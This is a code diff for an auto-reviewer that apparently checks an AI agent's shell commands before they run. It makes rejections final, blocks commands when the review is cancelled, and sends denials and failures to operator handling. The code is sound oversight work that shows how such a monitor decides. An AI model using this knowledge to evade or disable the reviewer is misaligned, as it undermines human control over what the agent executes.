                     showResult(`Auto-reviewer: ✓ ${decision.reason}`, "info");
                     return undefined; // allow through
-                } else {
-                    showResult(`Auto-reviewer: ✗ ${decision.reason}`, "warning");
-                    return { block: true, reason: `Auto-reviewer blocked: ${decision.reason}` };
                 }
+                // A rejection is final. Finish it outside this try so a
+                // notification or event error cannot start another review.
+                denied = decision;
+                break;
             } catch (err) {
                 lastError = err instanceof Error ? err : new Error(String(err));
+                if (ctx.signal?.aborted) break;
                 if (ctx.hasUI && attempt < MAX_REVIEW_ATTEMPTS) {
                     ctx.ui.notify(`Auto-review attempt ${attempt} failed: ${lastError.message.split("\n")[0].slice(0, 150)}`, "warning");
                 }
             }
         }
 
-        if (ctx.hasUI) ctx.ui.setStatus("auto-reviewer", undefined);
-
-        showResult(`Auto-reviewer failed: ${lastError!.message.split("\n")[0].slice(0, 150)}`, "warning");
-
-        if (ctx.hasUI) {
-            // All attempts failed — fall back to manual UI
-            const msg = lastError!.message;
-            const choice = await ctx.ui.select(
-                `⚠️  Auto-review failed (${MAX_REVIEW_ATTEMPTS} attempts): ${msg}\n\nCommand: ${command}\n\nAllow?`,
-                ["Yes", "No"],
-            );
-            if (choice !== "Yes") {
-                return { block: true, reason: "Auto-review failed and user declined" };
-            }
-            return undefined;
+        const handling = resolveDenialHandling(ctx.cwd, projectTrusted);
+        if (denied) {
+            showResult(`Auto-reviewer: ✗ ${denied.reason}`, "warning");
+            return finishStopped({
+                cause: "denied",
+                handling,
+                title: `Auto-reviewer denied: ${denied.reason}`,
+                blockReason: `Auto-reviewer blocked: ${denied.reason}`,
+                agentFeedback: REFUSAL_GUIDANCE,
+                askOperator: handling === "manual",
+            });
         }
 
-        return { block: true, reason: `Auto-review failed (${MAX_REVIEW_ATTEMPTS} attempts): ${lastError!.message}` };
+        if (ctx.hasUI) ctx.ui.setStatus("auto-reviewer", undefined);
+
+        // Esc aborts the review. That is a cancellation, not a failed review,
+        // so the agent must not be told to continue the cancelled work.
+        if (ctx.signal?.aborted) {
+            reviewCompleted = true;
+            if (costs.summary().pending === 0) billingTrackers.delete(costs);
+            return { block: true, reason: "Auto-review cancelled. The command was not executed." };
+        }
+
+        const errorLine = lastError!.message.split("\n")[0].slice(0, 150);
+        showResult(`Auto-reviewer failed: ${errorLine}`, "warning");
+        const failureHandling = resolveReviewFailureHandling(ctx.cwd, projectTrusted);
+        return finishStopped({
+            cause: "failed",
+            handling,
+            title: `Auto-review failed (${MAX_REVIEW_ATTEMPTS} attempts): ${errorLine}`,
+            blockReason: `Auto-review failed (${MAX_REVIEW_ATTEMPTS} attempts): ${errorLine}. The command was not executed.`,
+            agentFeedback: FAILURE_GUIDANCE,
+            askOperator: handling === "manual" || (handling === "block" && failureHandling === "ask"),
+        });
     });
 
     // Clean up status on session end
     pi.on("session_shutdown", async (_event, _ctx) => {
         for (const tracker of billingTrackers) tracker.dispose();
         billingTrackers.clear();
-        sessionAllowedCache.clear();
         activeSessionId = undefined;
     });
 }
